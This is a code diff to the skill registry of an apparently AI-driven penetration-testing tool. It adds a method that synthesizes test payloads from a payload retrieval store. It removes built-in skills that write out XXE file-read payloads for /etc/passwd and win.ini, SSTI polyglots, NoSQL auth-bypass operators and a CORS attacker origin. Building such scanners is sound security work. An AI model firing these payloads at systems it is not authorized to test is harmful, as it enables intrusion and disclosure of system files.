@@ -126,7 +126,7 @@ class SkillRegistry:
             return 0
 
         count = 0
-        for f in path.glob("*.y*ml"):
+        for f in path.rglob("*.y*ml"):
             try:
                 with open(f, "r", encoding="utf-8") as yf:
                     data = yaml.safe_load(yf)
@@ -184,112 +184,61 @@ class SkillRegistry:
                 matched.append(skill)
         return matched
 
+    @classmethod
+    def synthesize_skill(
+        cls,
+        category: str,
+        param_name: str = "input",
+        param_value: Any = "",
+        tech_stack: str = "",
+    ) -> PentestSkill:
+        """
+        Dynamically synthesizes an authentic PentestSkill using RAG offensive knowledge
+        for arbitrary or uncatalogued vulnerability categories.
+        """
+        cat_clean = category.strip().upper()
+        skill_id = f"dynamic_skill_{cat_clean.lower()}_{param_name}"
+
+        # Check if already cached
+        if skill_id in cls._skills:
+            return cls._skills[skill_id]
+
+        mutations = []
+        try:
+            from core.payload_rag import PayloadVectorRAG
+            rag = PayloadVectorRAG()
+            retrieved = rag.retrieve_payloads(f"{cat_clean} {param_name} {tech_stack}", top_k=4)
+            for i, p in enumerate(retrieved):
+                mutations.append({
+                    "label": f"rag_{cat_clean.lower()}_{i+1}",
+                    "value": p.get("payload", ""),
+                    "param": param_name,
+                })
+        except Exception:
+            pass
+
+        if not mutations:
+            val_str = str(param_value) if param_value else "test"
+            mutations = [
+                {"label": f"{cat_clean.lower()}_probe", "value": f"{val_str}'\"--/*"},
+                {"label": f"{cat_clean.lower()}_boundary", "value": f"{val_str}><script>#"},
+            ]
+
+        skill = PentestSkill(
+            id=skill_id,
+            category=cat_clean,
+            name=f"Dynamic Cognitive Pentest Skill: {cat_clean}",
+            description=f"AI-synthesized offensive testing capability for {cat_clean} on '{param_name}'.",
+            triggers={"param_names": [param_name]},
+            mutations=mutations,
+            invariant_type=f"{cat_clean.lower()}_invariant",
+            repeater_tab_prefix=f"AI-{cat_clean[:6]}",
+            severity="HIGH",
+        )
+        cls.register(skill)
+        return skill
 
 
-# Initialize built-in core skills
-def _register_builtin_skills():
-    # 1. CORS Insecure Reflection Skill
-    SkillRegistry.register(PentestSkill(
-        id="skill_cors_arbitrary_origin",
-        category="CORS",
-        name="CORS Arbitrary Origin Reflection & Credentials Disclosure",
-        description="Probes whether the server reflects arbitrary Origin headers with Access-Control-Allow-Credentials: true.",
-        triggers={
-            "param_names": ["origin", "api", "auth", "token", "user", "callback"],
-            "param_locations": ["header", "query"],
-        },
-        mutations=[
-            {"label": "evil_origin", "value": "https://attacker-origin.example.com", "param": "Origin", "location": "header"},
-            {"label": "null_origin", "value": "null", "param": "Origin", "location": "header"},
-        ],
-        invariant_type="cors_invariant",
-        repeater_tab_prefix="AI-CORS",
-        severity="HIGH",
-    ))
-
-    # 2. XML External Entity (XXE) Injection Skill
-    SkillRegistry.register(PentestSkill(
-        id="skill_xxe_system_entity_file_leak",
-        category="XXE",
-        name="XML External Entity Local File Disclosure",
-        description="Injects standard XML external entities (file:///etc/passwd, file:///c:/windows/win.ini) into XML bodies.",
-        triggers={
-            "content_types": ["xml", "soap", "application/xml", "text/xml"],
-            "param_names": ["xml", "data", "payload", "body"],
-        },
-        mutations=[
-            {
-                "label": "xxe_posix_passwd",
-                "value": '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]><stockCheck><productId>&xxe;</productId><storeId>1</storeId></stockCheck>',
-            },
-            {
-                "label": "xxe_win_ini",
-                "value": '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///c:/windows/win.ini"> ]><stockCheck><productId>&xxe;</productId><storeId>1</storeId></stockCheck>',
-            },
-        ],
-        invariant_type="xxe_invariant",
-        repeater_tab_prefix="AI-XXE",
-        severity="CRITICAL",
-    ))
-
-    # 3. Server-Side Template Injection (SSTI) Skill
-    SkillRegistry.register(PentestSkill(
-        id="skill_ssti_arithmetic_polyglot",
-        category="SSTI",
-        name="SSTI Arithmetic Polyglot Evaluation",
-        description="Injects arithmetic expressions into template parameters to prove server-side expression evaluation.",
-        triggers={
-            "param_names": ["template", "view", "name", "greeting", "preview", "msg", "content", "render"],
-        },
-        mutations=[
-            {"label": "ssti_jinja_twig", "value": "{{7*7}}"},
-            {"label": "ssti_freemarker_mako", "value": "${7*7}"},
-            {"label": "ssti_erb_ruby", "value": "<%= 7*7 %>"},
-        ],
-        invariant_type="ssti_arithmetic",
-        repeater_tab_prefix="AI-SSTI",
-        severity="CRITICAL",
-    ))
-
-    # 4. GraphQL Introspection Skill
-    SkillRegistry.register(PentestSkill(
-        id="skill_graphql_introspection",
-        category="GRAPHQL",
-        name="GraphQL Full Schema Introspection",
-        description="Queries __schema introspection on GraphQL endpoints to map hidden types, mutations, and queries.",
-        triggers={
-            "param_names": ["query", "graphql", "operationname"],
-            "content_types": ["json", "graphql"],
-        },
-        mutations=[
-            {
-                "label": "introspection_query",
-                "value": '{"query": "query IntrospectionQuery { __schema { queryType { name } types { name kind fields { name } } } }"}',
-            }
-        ],
-        invariant_type="graphql_introspection",
-        repeater_tab_prefix="AI-GRAPHQL",
-        severity="MEDIUM",
-    ))
-
-    # 5. NoSQL Injection Skill
-    SkillRegistry.register(PentestSkill(
-        id="skill_nosql_operator_injection",
-        category="NOSQLI",
-        name="NoSQL JSON Operator Injection ($ne / $regex)",
-        description="Injects MongoDB query operators ($ne, $regex) into authentication or search parameters.",
-        triggers={
-            "param_names": ["user", "username", "password", "token", "search", "filter", "id"],
-        },
-        mutations=[
-            {"label": "nosql_ne_true", "value": '{"$ne": null}'},
-            {"label": "nosql_regex_all", "value": '{"$regex": ".*"}'},
-        ],
-        invariant_type="nosqli_differential",
-        repeater_tab_prefix="AI-NOSQLI",
-        severity="CRITICAL",
-    ))
-
-
-_register_builtin_skills()
+# Load declarative skills from disk
 SkillRegistry.load_skills_directory("skills")
+
